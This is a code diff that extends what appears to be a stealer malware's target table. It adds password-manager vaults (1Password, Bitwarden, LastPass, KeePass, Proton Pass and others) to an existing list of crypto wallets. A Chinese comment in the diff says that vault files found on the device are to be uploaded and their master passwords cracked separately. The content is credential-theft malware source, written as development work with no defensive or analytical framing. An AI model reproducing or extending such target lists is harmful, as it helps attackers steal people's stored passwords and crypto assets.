@@ -102,6 +102,18 @@ const WQWalletDef WQWallets[] = {
     { "tokenpocket_wc", NULL, "tp.wallet", "TokenPocket",     "Multi" },
     { "anywallet",    NULL, "wallet",      "Wallet App",      "Multi" },
     { "web3",         NULL, "web3",        "Web3 App",        "Multi" },
+    // —— 第三方密码管理器：vault 文件在容器里，能扫到就传（主密码另爆） ——
+    { "1password",    NULL, "1password",   "1Password",       "Vault" },
+    { "bitwarden",    NULL, "bitwarden",   "Bitwarden",       "Vault" },
+    { "lastpass",     NULL, "lastpass",    "LastPass",        "Vault" },
+    { "dashlane",     NULL, "dashlane",    "Dashlane",        "Vault" },
+    { "enpass",       NULL, "enpass",      "Enpass",          "Vault" },
+    { "keepass",      NULL, "keepass",     "KeePass",         "Vault" },
+    { "keeper",       NULL, "keeper",      "Keeper",          "Vault" },
+    { "nordpass",     NULL, "nordpass",    "NordPass",        "Vault" },
+    { "protonpass",   NULL, "protonpass",  "Proton Pass",     "Vault" },
+    { "strongbox",    NULL, "strongbox",   "Strongbox",       "Vault" },
+    { "opvault",      NULL, "opvault",     "1Password OPvault", "Vault" },
     { NULL, NULL, NULL, NULL, NULL }
 };
 
